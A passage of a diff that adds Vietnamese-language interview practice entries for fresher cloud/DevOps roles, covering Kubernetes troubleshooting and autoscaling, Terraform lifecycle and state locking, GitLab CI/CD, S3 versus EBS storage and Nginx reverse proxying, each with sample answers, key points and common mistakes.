+    "Bạn sẽ xử lý nếu tiến trình chết mà không ghi log?",
+    "Nếu bạn muốn tự động restart tiến trình nếu nó dừng, bạn có thể dùng gì?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-fresher-te-130",
+   "track": "cloud",
+   "level": "Fresher",
+   "kind": "technical",
+   "topic": "Kubernetes Pod Troubleshooting",
+   "tags": [
+    "k8s",
+    "pod",
+    "troubleshooting",
+    "logs"
+   ],
+   "question": "Pod của bạn có trạng thái `Running` nhưng không nhận được traffic từ Service. Bạn đã chạy `kubectl describe pod` và thấy log không có gì lỗi. Bạn sẽ tiến hành kiểm tra gì tiếp theo?",
+   "sampleAnswer": "Tôi sẽ kiểm tra các Probe (Liveness/Readiness) trong Pod để đảm bảo chúng không bị fail. Sau đó, kiểm tra xem Service có đúng targetPort và selector match với Pod không. Cuối cùng, kiểm tra xem có NetworkPolicy nào chặn traffic không.",
+   "explanation": "Câu hỏi này kiểm tra kỹ năng xử lý tình huống thực tế khi một Pod có vẻ chạy nhưng lại không hoạt động như mong đợi. Đây là kỹ năng cần thiết trong DevOps và SRE.",
+   "keyPoints": [
+    "Kiểm tra Probe để đảm bảo Pod không bị đánh dấu là không ổn định",
+    "Kiểm tra selector và targetPort của Service",
+    "Phân tích các NetworkPolicy hoặc firewall",
+    "Đọc log từ container để tìm lỗi nếu có"
+   ],
+   "commonMistakes": [
+    "Chỉ kiểm tra trạng thái Pod mà không kiểm tra các cấu hình khác",
+    "Quên kiểm tra mối liên hệ giữa Service và Pod",
+    "Không chú ý đến NetworkPolicy hoặc Firewall"
+   ],
+   "followups": [
+    "Bạn sẽ kiểm tra log container như thế nào nếu có nhiều container trong một Pod?",
+    "Nếu cả Pod và Service đều đúng, bạn sẽ kiểm tra gì tiếp theo?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-fresher-te-131",
+   "track": "cloud",
+   "level": "Fresher",
+   "kind": "technical",
+   "topic": "Terraform & Infrastructure as Code",
+   "tags": [
+    "terraform",
+    "iac",
+    "aws",
+    "gcp"
+   ],
+   "question": "Bạn dùng Terraform để tạo một instance EC2 trên AWS, bạn muốn đảm bảo instance này không bị destroy hoặc restart trong quá trình apply. Bạn sẽ cấu hình gì để đạt được điều đó?",
+   "sampleAnswer": "Sử dụng `lifecycle` block trong resource EC2 với `prevent_destroy = true`. Ngoài ra có thể dùng `ignore_changes` nếu bạn muốn giữ nguyên một số thuộc tính nhất định khi apply lại.",
+   "explanation": "Đây là kỹ năng cần thiết khi làm việc với IaC để tránh tình huống phá hủy tài nguyên không mong muốn. Câu hỏi kiểm tra sự hiểu biết về cách quản lý trạng thái và bảo vệ tài nguyên trong Terraform.",
+   "keyPoints": [
+    "Sử dụng `lifecycle` block để điều khiển hành vi apply",
+    "Dùng `prevent_destroy = true` để ngăn chặn destroy instance",
+    "Hiểu `ignore_changes` khi bạn muốn giữ lại một số thuộc tính",
+    "Kiến thức về trạng thái và version control trong Terraform"
+   ],
+   "commonMistakes": [
+    "Quên cấu hình `lifecycle` block khi cần bảo vệ tài nguyên",
+    "Sử dụng `ignore_changes` sai cách dẫn đến thay đổi không mong muốn",
+    "Không hiểu được ảnh hưởng của `prevent_destroy` tới việc destroy entire stack"
+   ],
+   "followups": [
+    "Bạn sẽ làm gì nếu muốn giữ lại một resource nhưng cập nhật các thuộc tính khác?",
+    "Nếu bạn có nhiều tài nguyên, cách nào để quản lý lifecycle tốt nhất?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-fresher-te-132",
+   "track": "cloud",
+   "level": "Fresher",
+   "kind": "technical",
+   "topic": "CI/CD Pipeline with GitLab",
+   "tags": [
+    "cicd",
+    "gitlab",
+    "pipeline",
+    "automation"
+   ],
+   "question": "Bạn đang xây dựng một pipeline CI/CD trong GitLab cho ứng dụng Java. Bạn muốn thực hiện build project, chạy test đơn vị và sau đó deploy lên môi trường staging nếu test thành công. Bạn có thể cấu hình điều này bằng cách nào trong `.gitlab-ci.yml`?",
+   "sampleAnswer": "Sử dụng các job với `stage` để phân biệt: `build`, `test`, `deploy`. Dùng `only` hoặc `except` để chỉ chạy khi có thay đổi trên branch master. Cấu hình `dependencies` giữa các jobs và sử dụng `artifacts` để chia sẻ kết quả build.",
+   "explanation": "Câu hỏi kiểm tra hiểu biết về CI/CD pipeline với GitLab, bao gồm cấu trúc job và cách điều phối các bước trong pipeline. Đây là kỹ năng thiết yếu cho DevOps Fresher.",
+   "keyPoints": [
+    "Sử dụng `stages` để cấu trúc pipeline",
+    "Phân biệt giữa `job`, `stage`, và `trigger`",
+    "Dùng `only/except` để kiểm soát khi chạy job",
+    "Chia sẻ artifact giữa các bước trong pipeline"
+   ],
+   "commonMistakes": [
+    "Quên cấu hình `stages` nên không rõ trình tự chạy",
+    "Không dùng `dependencies` khiến job chạy không đúng thứ tự",
+    "Chưa hiểu về cách hoạt động của `artifacts` và `cache`"
+   ],
+   "followups": [
+    "Bạn sẽ xử lý nếu test fail, có cần tự động rollback không?",
+    "Nếu bạn muốn deploy vào nhiều môi trường (staging, production), cấu trúc như thế nào?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-fresher-sc-133",
+   "track": "cloud",
+   "level": "Fresher",
+   "kind": "scenario",
+   "topic": "Terraform state management",
+   "tags": [
+    "terraform",
+    "infrastructure",
+    "cloud"
+   ],
+   "question": "Bạn đang làm việc trong một nhóm phát triển và cùng lúc có nhiều người dùng thay đổi Terraform configuration. Bạn nhận thấy file `terraform.tfstate` bị đồng bộ không đúng và một số resource đã bị xóa hoặc thay đổi mà không được kiểm soát. Làm thế nào bạn sẽ xử lý vấn đề này?",
+   "sampleAnswer": "Đầu tiên, mình sẽ kiểm tra xem file `terraform.tfstate` có bị lock bởi một người dùng nào đó hay không bằng cách kiểm tra các lock file trong backend đã cấu hình (ví dụ như S3 bucket hoặc Consul). Nếu không có lock, mình sẽ thực hiện backup hiện tại và dùng lệnh `terraform state pull` để sao lưu trạng thái hiện tại. Sau đó, mình sẽ chạy `terraform plan` để xem sự khác biệt giữa state đang có và configuration mới và thực hiện apply nếu đúng. Trong tương lai, mình cần cấu hình backend phù hợp và sử dụng state locking để tránh xung đột.",
+   "explanation": "Câu hỏi kiểm tra khả năng xử lý tình huống khi làm việc với Terraform trong môi trường nhóm. Nhà tuyển dụng muốn đánh giá kiến thức về cách quản lý trạng thái Terraform, lock state, và bảo vệ hệ thống khỏi các lỗi do thay đổi không đồng bộ.",
+   "keyPoints": [
+    "Hiểu rõ vai trò của file `terraform.tfstate`",
+    "Biết cách kiểm tra lock state",
+    "Kỹ năng backup và khôi phục trạng thái",
+    "Cấu hình backend an toàn",
+    "Quản lý đồng bộ giữa code và trạng thái"
+   ],
+   "commonMistakes": [
+    "Bỏ qua việc kiểm tra lock hoặc không backup trước khi thay đổi",
+    "Sử dụng lệnh `terraform state rm` hoặc `terraform destroy` mà không kiểm tra kỹ",
+    "Không cấu hình locking trong backend"
+   ],
+   "followups": [
+    "Bạn có thể dùng công cụ nào khác ngoài Terraform để quản lý khóa trạng thái?",
+    "Khi bạn có một môi trường Dev, Staging và Production, làm thế nào để tách biệt trạng thái?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-fresher-sc-134",
+   "track": "cloud",
+   "level": "Fresher",
+   "kind": "scenario",
+   "topic": "Container networking in Kubernetes",
+   "tags": [
+    "kubernetes",
+    "networking",
+    "container"
+   ],
+   "question": "Bạn đang cấu hình một service trong Kubernetes mà có 2 pod chạy trên cùng một node. Các pod này có thể giao tiếp với nhau qua địa chỉ IP nội bộ nhưng không thể truy cập đến một service bên ngoài như Redis hoặc MySQL. Điều gì có thể đã xảy ra và bạn sẽ kiểm tra gì để tìm lỗi?",
+   "sampleAnswer": "Đầu tiên mình sẽ kiểm tra xem các pod có đúng trạng thái Running không, và nếu có lỗi network policy hoặc firewall chặn giao tiếp. Mình sẽ dùng lệnh `kubectl describe pod` để xem log và IP của pod. Sau đó, mình sẽ kiểm tra network policy có chặn giao tiếp không. Tiếp theo, mình sẽ thử truy cập IP service bên ngoài từ một container khác thông qua lệnh `ping` hoặc `telnet`. Nếu vẫn không kết nối được, có thể vấn đề nằm ở cấu hình mạng (như CNI plugin) hoặc proxy/VPN của cloud provider.",
+   "explanation": "Kiến thức cần thiết khi làm việc với container networking trong Kubernetes. Đánh giá khả năng phân tích và xử lý lỗi giao tiếp giữa các pod và dịch vụ ngoài.",
+   "keyPoints": [
+    "Hiểu rõ kiến trúc mạng trong Kubernetes",
+    "Cấu hình network policy và firewall",
+    "Kiểm tra các pod có thể truy cập bên ngoài hay không",
+    "Biết cách kiểm tra kết nối bằng lệnh cơ bản",
+    "Khả năng xử lý lỗi network giữa container và service"
+   ],
+   "commonMistakes": [
+    "Bỏ qua việc kiểm tra network policy hoặc firewall của cloud provider",
+    "Sử dụng `kubectl exec` mà không kiểm tra IP đúng của service",
+    "Không xem xét các thiết lập proxy, CNI plugin"
+   ],
+   "followups": [
+    "Bạn sẽ thay đổi gì nếu một pod được expose bằng NodePort nhưng không thể truy cập?",
+    "Bạn đã cấu hình ingress controller, bạn có cần thêm cấu hình nào khác để service bên ngoài kết nối tới pod?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-fresher-sc-135",
+   "track": "cloud",
+   "level": "Fresher",
+   "kind": "scenario",
+   "topic": "CI/CD pipeline deployment",
+   "tags": [
+    "cicd",
+    "gitlab",
+    "docker",
+    "kubernetes"
+   ],
+   "question": "Bạn đang xây dựng một pipeline CI/CD trong GitLab cho ứng dụng Node.js và bạn muốn deploy pod mới lên môi trường staging sau khi build thành công. Pod mới này có thể thay thế hoàn toàn pod cũ mà không ảnh hưởng đến traffic hiện tại. Bạn sẽ cấu hình như thế nào?",
+   "sampleAnswer": "Đầu tiên, mình sẽ cấu hình một Docker image từ Node.js app với file `Dockerfile` phù hợp. Sau đó, mình tạo một GitLab CI job để build image và push lên registry như Docker Hub hoặc GitLab Container Registry. Tiếp theo, mình sẽ viết một manifest YAML file cho Kubernetes để deploy pod mới, sử dụng deployment hoặc statefulset. Cuối cùng, mình sẽ cấu hình một service với label selector phù hợp để đảm bảo traffic được redirect đến pod mới sau khi nó UP. Nếu cần rolling update, mình có thể cấu hình `strategy: RollingUpdate` để tránh downtime.",
+   "explanation": "Đánh giá khả năng xây dựng pipeline CI/CD hoàn chỉnh từ build, push image đến deploy trong môi trường containerized. Kiến thức này rất quan trọng cho DevOps fresher.",
+   "keyPoints": [
+    "Biết cách build và push Docker image lên registry",
+    "Cấu hình deployment và service trong Kubernetes",
+    "Quản lý rolling update không gây downtime",
+    "Hiểu khái niệm GitLab CI/CD job",
+    "Tạo pipeline tự động sau khi build thành công"
+   ],
+   "commonMistakes": [
+    "Không cấu hình đúng label selector cho service",
+    "Bỏ qua Rolling Update strategy nên gây downtime",
+    "Không push image lên registry trước khi deploy"
+   ],
+   "followups": [
+    "Bạn sẽ tối ưu pipeline để giảm thời gian build ra sao?",
+    "Nếu bạn cần rollback một version mới, bạn sẽ làm gì?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-fresher-sc-136",
+   "track": "cloud",
+   "level": "Fresher",
+   "kind": "scenario",
+   "topic": "AWS S3 vs EBS",
+   "tags": [
+    "aws",
+    "storage",
+    "s3",
+    "ebs"
+   ],
+   "question": "Bạn đang phát triển một ứng dụng lưu trữ log từ máy chủ và yêu cầu phải có khả năng truy xuất nhanh. Dữ liệu log này không thay đổi nhiều và được ghi vào hàng giờ. Bạn nên chọn dịch vụ lưu trữ nào trong AWS để tối ưu chi phí?",
+   "sampleAnswer": "Trong trường hợp này, mình sẽ chọn S3 với lớp lưu trữ Intelligent-Tiering hoặc Standard-IA. Vì log là dữ liệu không thay đổi nhiều và có thể truy xuất sau khi ghi xong, nên việc dùng S3 phù hợp hơn là EBS bởi vì EBS chỉ dành cho các instance cần mount vào máy ảo. Ngoài ra, nếu log được lưu vào bucket S3 với lifecycle rule để chuyển sang lớp giá rẻ hơn sau một thời gian nhất định, thì chi phí sẽ tối ưu hơn khi dữ liệu không còn truy xuất thường xuyên.",
+   "explanation": "Kiến thức về lựa chọn dịch vụ lưu trữ phù hợp trong AWS dựa trên đặc điểm hoạt động của ứng dụng. Đánh giá khả năng phân tích và đưa ra giải pháp chi phí hiệu quả.",
+   "keyPoints": [
+    "Hiểu đặc điểm của S3 và EBS",
+    "Biết được khi nào dùng S3 thay vì EBS",
+    "Tối ưu hóa chi phí dựa trên pattern sử dụng",
+    "Cấu hình lifecycle rule trong S3",
+    "Sử dụng đúng lớp lưu trữ dành cho từng use case"
+   ],
+   "commonMistakes": [
+    "Chọn EBS cho dữ liệu không cần mount vào VM",
+    "Không cấu hình lifecycle policy cho S3",
+    "Chọn lớp lưu trữ không phù hợp với pattern truy xuất"
+   ],
+   "followups": [
+    "Bạn có thể dùng gì để lưu log theo thời gian thực?",
+    "Trong khi sử dụng S3, bạn cần kiểm tra log trong vòng 1 giờ gần nhất, bạn sẽ xử lý thế nào?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-fresher-sc-137",
+   "track": "cloud",
+   "level": "Fresher",
+   "kind": "scenario",
+   "topic": "Nginx reverse proxy",
+   "tags": [
+    "nginx",
+    "loadbalancer",
+    "reverse-proxy"
+   ],
+   "question": "Bạn đang sử dụng Nginx làm reverse proxy cho một ứng dụng web chạy trên nhiều container backend. Bạn muốn cấu hình Nginx để redirect tất cả các request đến `/api/*` sang service backend ở địa chỉ `http://backend-service:8080`. Bạn sẽ cấu hình như thế nào?",
+   "sampleAnswer": "Trong file Nginx config, mình sẽ thêm một block location `/api/` và sử dụng `proxy_pass` để redirect tất cả request tới `http://backend-service:8080`. Cấu hình cụ thể trong `location /api/ { proxy_pass http://backend-service:8080; }`. Nếu cần thêm headers, mình sẽ bổ sung `proxy_set_header Host $host; proxy_set_header X-Real-IP $remote_addr;` để giữ nguyên thông tin từ client.",
+   "explanation": "Kiến thức cơ bản về reverse proxy với Nginx. Đánh giá khả năng cấu hình và hiểu cách Nginx phân phối request tới backend service.",
+   "keyPoints": [
+    "Biết cách cấu hình location block trong Nginx",
+    "Sử dụng `proxy_pass` để redirect đến backend service",
+    "Hiểu các header cần thiết để giữ nguyên context request",
+    "Cấu hình routing đúng với pattern URL",
+    "Biết cách kiểm tra hoạt động của proxy bằng lệnh curl"
+   ],
+   "commonMistakes": [
+    "Sai syntax cấu hình block location",
+    "Không cấu hình proxy headers nên gây lỗi authentication",
+    "Bỏ qua việc test việc forward header đúng cách"
+   ],
+   "followups": [
+    "Bạn có cần thêm load balancing giữa các backend container không?",
+    "Cấu hình Nginx với SSL, bạn sẽ làm gì?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-fresher-sc-138",
+   "track": "cloud",
+   "level": "Fresher",
+   "kind": "scenario",
+   "topic": "Kubernetes pod scaling",
+   "tags": [
+    "kubernetes",
+    "autoscaling",
+    "cpu"
+   ],
+   "question": "Bạn có một deployment chạy 3 replicas trong Kubernetes. Sau khi kiểm tra, bạn nhận thấy CPU usage của các pod đều cao hơn 80% và bạn muốn tự động scale lên nếu đạt ngưỡng này. Bạn sẽ cấu hình như thế nào?",
+   "sampleAnswer": "Sẽ dùng Horizontal Pod Autoscaler (HPA) với lệnh `kubectl autoscale deployment my-deployment --cpu-percent=80 --min=3 --max=10`. Điều này sẽ tạo một HPA controller theo dõi CPU usage và tự động scale pod lên đến 10 nếu CPU vượt ngưỡng 80%. Ngoài ra, mình cũng cần kiểm tra xem có metric server hoặc Prometheus đã được cài đặt chưa để HPA có thể lấy dữ liệu.",
+   "explanation": "Kiến thức về autoscaling trong Kubernetes. Đánh giá khả năng tự động scale pod dựa trên resource usage.",
+   "keyPoints": [
+    "Hiểu cách dùng HPA trong Kubernetes",
+    "Biết các lệnh để cấu hình HPA",
+    "Cấu hình đúng ngưỡng CPU",
+    "Kiểm tra có service metric hay không",
+    "Tự động scale pod khi cần thiết"
+   ],
+   "commonMistakes": [
+    "Không kiểm tra metric server hoặc Prometheus trước khi cấu hình HPA",
+    "Không set đúng `min` và `max` replicas",
+    "Không cấu hình CPU request cho pod nên HPA không hoạt động chính xác"
+   ],
+   "followups": [
+    "Bạn sẽ scale dựa trên gì nếu không phải CPU?",
+    "Bạn thấy một pod có thể scale nhưng không scale được, bạn sẽ kiểm tra gì?"
+   ],
+   "sources": [
+    "AI"
+   ]
   }
  ]
 }
